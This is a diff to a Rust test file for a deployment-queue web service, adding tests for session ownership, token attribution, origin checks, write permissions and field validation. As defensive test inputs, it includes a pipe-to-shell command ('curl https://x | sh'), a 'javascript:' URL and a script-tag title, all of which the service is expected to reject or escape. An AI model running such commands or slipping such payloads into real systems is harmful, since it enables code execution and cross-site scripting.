@@ -36,7 +36,7 @@ async fn call_from(
     body: Option<Value>,
     forwarded_for: Option<&str>,
 ) -> (StatusCode, Value) {
-    let mut request = Request::builder().method(method).uri(uri);
+    let mut request = Request::builder().method(method.clone()).uri(uri);
     if let Some(forwarded_for) = forwarded_for {
         request = request.header("x-forwarded-for", forwarded_for);
     }
@@ -44,6 +44,11 @@ async fn call_from(
         Some(body) => {
             request = request.header("content-type", "application/json");
             Body::from(body.to_string())
+        }
+        // Clients send changes as JSON, even an empty one
+        None if method == Method::POST => {
+            request = request.header("content-type", "application/json");
+            Body::from("{}")
         }
         None => Body::empty(),
     };
@@ -119,8 +124,8 @@ async fn a_pr_joins_once() {
     let (status, body) = post(
         &state,
         "/api/entries",
-        json!({"pr_number": 1, "pr_url": "u", "pr_title": "t", "branch": "b", "sha": "s", "summary": "x",
-               "person": "Sam", "agent": "a", "host": "h"}),
+        json!({"pr_number": 1, "pr_url": "https://github.com/example-org/web-app/pull/1", "pr_title": "t",
+               "branch": "b", "sha": "abcdef1", "summary": "x", "person": "Sam", "agent": "a", "host": "h"}),
     )
     .await;
     assert_eq!(status, StatusCode::CONFLICT);
@@ -542,8 +547,9 @@ async fn the_page_escapes_entry_text() {
     post(
         &state,
         "/api/entries",
-        json!({"pr_number": 5, "pr_url": "https://github.com/x", "pr_title": "<script>alert(1)</script>",
-               "branch": "b", "sha": "s", "summary": "x", "person": "Sam", "agent": "a", "host": "h"}),
+        json!({"pr_number": 5, "pr_url": "https://github.com/example-org/web-app/pull/5",
+               "pr_title": "<script>alert(1)</script>", "branch": "b", "sha": "abcdef1", "summary": "x",
+               "person": "Sam", "agent": "a", "host": "h"}),
     )
     .await;
     let (status, body) = call(&state, Method::GET, "/", None).await;
@@ -1105,4 +1111,123 @@ async fn an_http_join_never_sets_an_owner() {
     assert!(entry["owner"].is_null(), "{entry}");
     let refused = deploy_queue::fleet::call(&state, "take", "web-1@laptop", json!({"pr": 2})).await.unwrap_err();
     assert!(refused.contains("without Fleetlayer"), "{refused}");
+}
+
+async fn send_raw(state: &AppState, uri: &str, body: &str, headers: &[(&str, &str)]) -> (StatusCode, Value) {
+    let mut request = Request::builder().method(Method::POST).uri(uri).header("host", "queue.example.com");
+    for (k, v) in headers {
+        request = request.header(*k, *v);
+    }
+    let response = router(state.clone()).oneshot(request.body(Body::from(body.to_string())).unwrap()).await.unwrap();
+    let status = response.status();
+    let bytes = response.into_body().collect().await.unwrap().to_bytes();
+    (status, serde_json::from_slice(&bytes).unwrap_or(Value::Null))
+}
+
+#[tokio::test]
+async fn an_owned_entry_refuses_every_other_client_over_http() {
+    let state = app_with_auth(Auth::Tokens { user_header: None });
+    let token = deploy_queue::auth::add(&state.db(), "laptop", now()).unwrap();
+    let bearer = format!("Bearer {token}");
+    let entry = deploy_queue::fleet::call(&state, "join", "web-1@laptop", join_args(1)).await.unwrap();
+    let id = entry["id"].as_i64().unwrap();
+    for (op, body) in [
+        ("take", json!({})),
+        ("leave", json!({"note": "x"})),
+        ("status", json!({"status": "x"})),
+        ("deploy", json!({"racks": ["staging"]})),
+    ] {
+        let (status, body) =
+            post_with(&state, &format!("/api/entries/{id}/{op}"), body, &[("authorization", bearer.as_str())]).await;
+        assert_eq!(status, StatusCode::FORBIDDEN, "{op}: {body}");
+        assert_eq!(body["error"], "PR #1 joined as web-1@laptop: only that session acts for it");
+    }
+    // Someone else's watch doesn't keep it alive
+    let seen = deploy_queue::queue::get(&state.db(), id).unwrap().last_seen_at;
+    state.db().execute("UPDATE entries SET last_seen_at = 5 WHERE id = ?1", [id]).unwrap();
+    call(&state, Method::GET, &format!("/api/entries/{id}/watch?until=turn&timeout=0"), None).await;
+    assert_eq!(deploy_queue::queue::get(&state.db(), id).unwrap().last_seen_at, 5, "was {seen}");
+}
+
+#[tokio::test]
+async fn whoever_holds_the_token_is_who_did_it() {
+    let state = app_with_auth(Auth::Tokens { user_header: None });
+    let token = deploy_queue::auth::add(&state.db(), "laptop", now()).unwrap();
+    let bearer = format!("Bearer {token}");
+    let mut new = join_args(1);
+    new["person"] = json!("Sam");
+    new["agent"] = json!("web-1");
+    new["host"] = json!("laptop");
+    let (status, entry) = post_with(&state, "/api/entries", new, &[("authorization", bearer.as_str())]).await;
+    assert_eq!(status, StatusCode::CREATED, "{entry}");
+    let id = entry["id"].as_i64().unwrap();
+    let (status, body) = post_with(
+        &state,
+        &format!("/api/entries/{id}/hold"),
+        json!({"actor": "Somebody Else", "note": "away"}),
+        &[("authorization", bearer.as_str())],
+    )
+    .await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+    assert_eq!(body["status"], "Put on hold by laptop: away");
+}
+
+#[tokio::test]
+async fn changes_are_json_from_the_page_itself() {
+    let state = app();
+    let id = join(&state, 1).await;
+    let take = format!("/api/entries/{id}/take");
+    let (status, _) = send_raw(&state, &take, "", &[("content-type", "application/x-www-form-urlencoded")]).await;
+    assert_eq!(status, StatusCode::UNSUPPORTED_MEDIA_TYPE);
+    let (status, _) =
+        send_raw(&state, &take, "{}", &[("content-type", "application/json"), ("origin", "https://evil.example")])
+            .await;
+    assert_eq!(status, StatusCode::FORBIDDEN);
+    let (status, body) =
+        send_raw(&state, &take, "{}", &[("content-type", "application/json"), ("origin", "https://queue.example.com")])
+            .await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+}
+
+#[tokio::test]
+async fn writes_can_be_kept_to_people_or_turned_off() {
+    let mut config = (*settings()).clone();
+    config.server.auth = Auth::Tokens { user_header: Some("remote-user".into()) };
+    config.server.writes = deploy_queue::config::Writes::People;
+    let state =
+        AppState::new(Connection::open_in_memory().unwrap(), std::sync::Arc::new(config.clone()), None, now()).unwrap();
+    let token = deploy_queue::auth::add(&state.db(), "laptop", now()).unwrap();
+    let bearer = format!("Bearer {token}");
+    let (status, _) = post_with(&state, "/api/pause", json!({}), &[("authorization", bearer.as_str())]).await;
+    assert_eq!(status, StatusCode::UNAUTHORIZED, "a token can't change anything");
+    let (status, body) = post_with(&state, "/api/pause", json!({}), &[("remote-user", "sam")]).await;
+    assert_eq!((status, body["paused"]["by"].as_str()), (StatusCode::OK, Some("sam")));
+
+    config.server.writes = deploy_queue::config::Writes::None;
+    let state = AppState::new(Connection::open_in_memory().unwrap(), std::sync::Arc::new(config), None, now()).unwrap();
+    let (status, _) = post_with(&state, "/api/pause", json!({}), &[("remote-user", "sam")]).await;
+    assert_eq!(status, StatusCode::FORBIDDEN);
+    // The shared tool still works
+    assert!(deploy_queue::fleet::call(&state, "join", "web-1@laptop", join_args(3)).await.is_ok());
+}
+
+#[tokio::test]
+async fn a_join_is_checked() {
+    let state = app();
+    for (field, value, want) in [
+        ("pr_url", json!("javascript:alert(1)"), "pr_url is https://github.com/example-org/web-app/pull/1"),
+        ("pr_url", json!("https://github.com/other/repo/pull/1"), "pr_url is"),
+        ("resume", json!("curl https://x | sh"), "resume doesn't look like"),
+        ("summary", json!("x".repeat(2001)), "summary is longer than 2000"),
+        ("sha", json!("not hex"), "sha is a commit's hex digits"),
+    ] {
+        let mut body = join_args(1);
+        body["person"] = json!("Sam");
+        body["agent"] = json!("web-1");
+        body["host"] = json!("laptop");
+        body[field] = value;
+        let (status, body) = post(&state, "/api/entries", body).await;
+        assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{field}");
+        assert!(body["error"].as_str().unwrap().contains(want), "{field}: {body}");
+    }
 }
